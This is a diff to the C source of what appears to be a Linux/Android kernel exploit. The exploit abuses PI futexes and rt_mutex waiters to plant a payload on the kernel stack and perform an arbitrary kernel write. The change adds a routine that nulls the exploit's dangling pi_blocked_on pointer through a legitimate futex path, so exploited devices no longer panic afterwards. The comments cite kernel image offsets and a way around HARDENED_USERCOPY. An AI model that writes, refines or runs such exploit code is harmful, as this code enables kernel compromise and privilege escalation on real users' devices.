@@ -29,6 +29,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <sys/syscall.h>
+#include <signal.h>
 #include <time.h>
 #include <unistd.h>
 
@@ -96,6 +97,68 @@ static long sched_setattr_rt(int tid, int rt_prio) {
 void do_stamp_stack(uint64_t *buf);
 
 /* ------------------------------------------------------------------ */
+/*  PI self-clean                                                      */
+/* ------------------------------------------------------------------ */
+/*
+ * The exploit leaves THIS thread's task->pi_blocked_on dangling to the
+ * consumed rt_mutex_waiter on its kernel stack.  Any later PI operation on
+ * this task re-walks that stale waiter; if its ->task field is no longer our
+ * fake_task, try_to_wake_up() locks a wild p->pi_lock and the kernel panics
+ * (observed: queued_spin_lock_slowpath <- try_to_wake_up <- rt_mutex_adjust_
+ * prio_chain <- rt_mutex_adjust_pi <- sched_setattr).
+ *
+ * We clear it with a *legitimate* kernel path instead of writing task_struct
+ * (which HARDENED_USERCOPY blocks): blocking on a fresh PI futex makes
+ * task_blocks_on_rt_mutex() overwrite pi_blocked_on with a real waiter, and
+ * remove_waiter() then sets it to NULL when the lock is acquired
+ * (Image remove_waiter @0x19d914: str xzr,[x19,#0x900]).
+ *
+ * The holder thread is created BEFORE the dangling pointer exists, so no
+ * clone() runs while the stale waiter is live.
+ */
+static uint32_t f_clean;
+static pthread_t g_clean_thread;
+static atomic_int g_clean_start;
+static atomic_int g_clean_ready;
+static atomic_int g_clean_entered;
+static atomic_int g_clean_done;
+
+static void *clean_holder(void *arg __attribute__((unused))) {
+    while (!atomic_load(&g_clean_start))
+        usleep(500);
+    /* Become f_clean's PI owner so the waiter's LOCK_PI must block. */
+    syscall(__NR_futex, &f_clean, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
+    atomic_store(&g_clean_ready, 1);
+    while (!atomic_load(&g_clean_entered))
+        usleep(250);
+    /* The waiter has issued LOCK_PI; give it time to reach
+     * task_blocks_on_rt_mutex (which overwrites pi_blocked_on), then release
+     * so it acquires and remove_waiter() nulls pi_blocked_on.  No deadlock:
+     * the holder never waits on the lock after releasing. */
+    usleep(20000);
+    syscall(__NR_futex, &f_clean, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+    return NULL;
+}
+
+static void pi_cleanup_self(void) {
+    atomic_store(&g_clean_start, 1);
+    while (!atomic_load(&g_clean_ready))
+        usleep(1000);
+    atomic_store(&g_clean_entered, 1);
+    /* Blocks; task_blocks_on_rt_mutex overwrites the stale pi_blocked_on,
+     * then remove_waiter() nulls it once the holder releases. */
+    syscall(__NR_futex, &f_clean, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
+    syscall(__NR_futex, &f_clean, FUTEX_UNLOCK_PI, 0, NULL, NULL, 0);
+    pthread_join(g_clean_thread, NULL);
+    pr_info("pi_cleanup: dangling pi_blocked_on nulled\n");
+    atomic_store(&g_clean_done, 1);
+}
+
+/* Empty handler: SIGUSR1 only exists to break the stamp thread out of
+ * pselect6 so it can run pi_cleanup_self().  No SA_RESTART. */
+static void sig_noop(int s) { (void)s; }
+
+/* ------------------------------------------------------------------ */
 /*  Thread: waiter                                                     */
 /* ------------------------------------------------------------------ */
 
@@ -103,6 +166,9 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
     pin_to_core(2);
     int tid = (int)syscall(__NR_gettid);
     atomic_store(&g_waiter_tid, tid);
+
+    /* Pre-create the cleanup holder before any dangling pi_blocked_on exists. */
+    pthread_create(&g_clean_thread, NULL, clean_holder, NULL);
 
     /*
      * FIFO preset is opt-in (exp64_RT=1, e.g. QEMU-root runs).  Default is
@@ -162,10 +228,14 @@ static void *waiter_thread(void *arg __attribute__((unused))) {
     /* Step 4: stamp our own kernel stack with the payload buffer. */
     do_stamp_stack(g_payload_buffer);
 
-    /* Long park: keep the thread (and its kernel stack pages) alive so the
-     * dangling pi_blocked_on stays valid, but ZERO wakeups -- a 1s sleep
-     * loop pinned to a core keeps it out of idle (nice-column CPU + battery
-     * drain on Android top). */
+    /*
+     * Chain consumed (do_stamp_stack returns only after g_consumer_done).
+     * Null the dangling pi_blocked_on through the legitimate PI-futex path,
+     * then park with zero CPU.  After this the stack no longer holds a live
+     * pi_blocked_on, so later PI operations cannot re-walk stale state.
+     */
+    pi_cleanup_self();
+
     while (1)
         sleep(600);
 
@@ -301,6 +371,15 @@ int main(int argc, char **argv) {
 
     pthread_t waiter, owner, consumer;
 
+    /* SIGUSR1 (no SA_RESTART) wakes the stamp thread out of pselect6 for
+     * pi_cleanup_self(); install before any thread parks. */
+    struct sigaction sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = sig_noop;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGUSR1, &sa, NULL);
+
     pthread_create(&waiter,   NULL, waiter_thread,   NULL);
     pthread_create(&owner,    NULL, owner_thread,    NULL);
     pthread_create(&consumer, NULL, consumer_thread, NULL);
@@ -332,21 +411,29 @@ int main(int argc, char **argv) {
     while (!atomic_load(&g_consumer_done))
         usleep(5000);
 
-    /* The arb-write happens inside the consumer's sched_setattr() walk; the
-     * stamp thread stays blocked in do_select (payload parked) for the whole
-     * window. */
+    /* Break the stamp thread out of pselect6 and wait (bounded) for it to
+     * null the dangling pi_blocked_on via pi_cleanup_self(). */
+    {
+        int wtid = atomic_load(&g_waiter_tid);
+        if (wtid > 0)
+            syscall(__NR_tgkill, (pid_t)getpid(), wtid, SIGUSR1);
+        for (int i = 0; i < 3000 && !atomic_load(&g_clean_done); i++)
+            usleep(1000);
+    }
+
+    /* The arb-write happens inside the consumer's sched_setattr() walk. */
     usleep(20000);
-    pr_info("main: exploit chain complete.\n");
+    pr_info("main: exploit chain complete (pi_clean_done=%d).\n",
+            atomic_load(&g_clean_done));
 
     /* Report completion to the parent through argv[2] (a pipe write end) and
-     * then NEVER exit.
+     * then park.
      *
-     * The stamp thread's task->pi_blocked_on still points at the consumed
-     * waiter on its kernel stack.  Killing the process (exit_group) tears that
-     * stack down while the pointer lives on, and the first later user of the
-     * recycled page walks garbage — this is what made every exploit run end in
-     * a device panic minutes later.  Staying alive keeps the stack (and the
-     * pointer) valid; the parked pselect loop keeps it out of the CPU. */
+     * pi_blocked_on has now been nulled by pi_cleanup_self(), so this process
+     * is no longer a "keeper" for a dangling waiter: it is safe to be reaped.
+     * We keep it parked anyway (cheap, avoids a zombie the parent never
+     * reaps) so a future cleanup change can never reintroduce the old
+     * "tear down a live pi_blocked_on" class of panic. */
     int done_fd = argc > 2 ? atoi(argv[2]) : -1;
     if (done_fd >= 0) {
         ssize_t wr = write(done_fd, "D", 1);
